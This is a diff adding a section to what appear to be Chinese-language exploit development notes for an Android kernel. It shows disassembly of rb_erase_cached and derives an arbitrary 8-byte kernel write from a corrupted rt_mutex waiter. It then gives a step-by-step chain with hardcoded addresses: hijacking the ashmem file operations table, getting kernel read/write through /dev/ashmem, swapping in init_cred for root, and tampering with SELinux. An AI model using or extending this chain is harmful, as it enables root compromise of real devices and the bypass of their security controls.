@@ -1805,3 +1805,38 @@ fake lock->owner          = waiter+0x30 = fs+0x20
 ⇒ 若 [11] 执行，写只读页必 KP："write to read-only memory at 0xffffff800a4e5200"
 ⇒ 这就是设备侧任意写的直接证据
 ```
+
+## A162 ★★★★★★★★★★★ 写原语反汇编定案：str pc,[rb_left]（值=waiter，地址=可控）
+
+### 设备 rb_erase_cached（0xffffff800996fa9c）关键路径
+```asm
++0x00: ldp  x9,x8,[x0,#8]      ; x9=node->rb_right(+8), x8=node->rb_left(+0x10)
++0x1c: cbz  x9, +0x78          ; rb_right==NULL ⇒ fb14（"右子空、左子非空"分支）
+fb14:  ldr  x10,[x0]           ; x10 = node->__rb_parent_color (pc)
+fb18:  ands x9,x10,#~3         ; x9 = parent
+fb1c:  str  x10,[x8]           ; ★ *(rb_left) = pc        ← 8 字节内核写
+fb20:  b.eq ...                ; parent==0 则跳过后续
+fb24:  ldr  x10,[x9,#16]       ; parent->rb_left
+fb2c:  b.eq ...                ; ==node 则另一支
+fb30:  str  x8,[x9,#8]         ; parent->rb_right = rb_left ← 第二次写（落在 parent 上）
+```
+### 语义（结合我们的可控面）
+```
+写地址 = node->rb_left  = waiter+0x10 = fs+0x00  ← **完全可控**
+写值   = node->pc       = waiter+0x00（不可控，回滚后为 RB_CLEAR_NODE 写入的 &waiter）
+前提   = node->rb_right (+0x08) == NULL（回滚后该节点被 dequeue，rb_right 保持 NULL ✓）
+       = parent(=pc&~3=&waiter) 可解引用（是我们自己的栈 ✓）
+⇒ **能力：把一个已知的内核栈地址（waiter）写到任意内核地址**
+   waiter 地址可由 perf 采样（A157）算出 ⇒ 相当于"已知值"的任意 8 字节写
+```
+### 通往任意读写（与公开链同构，但假 fops 放栈上）
+```
+① TARGET = &ashmem_miscs[0].fops = ashmem_misc+0x10 = 0xffffff800ad65620
+   ⇒ *(0xffffff800ad65620) = waiter ⇒ ashmem_misc.fops 指向我们栈上的表
+② 再次 stamp（W 线程 pselect），把栈上表的槽写成：
+     fops+0x10 (=waiter+0x10 = fs+0x00) = configfs_read_file   (0xffffff8008396054)
+     fops+0x18 (=waiter+0x18 = fs+0x08) = configfs_write_bin_file(0xffffff8008396554)
+     其余槽（llseek/ioctl/mmap/open/release/show_fdinfo）按需填真 ashmem 函数或 0
+③ open("/dev/ashmem") 后 read()/write() ⇒ 任意内核读写
+④ *(task+0x7f8) = init_cred (0xffffff800a4e50d0) ⇒ getuid()==0；再写 selinux 状态
+```
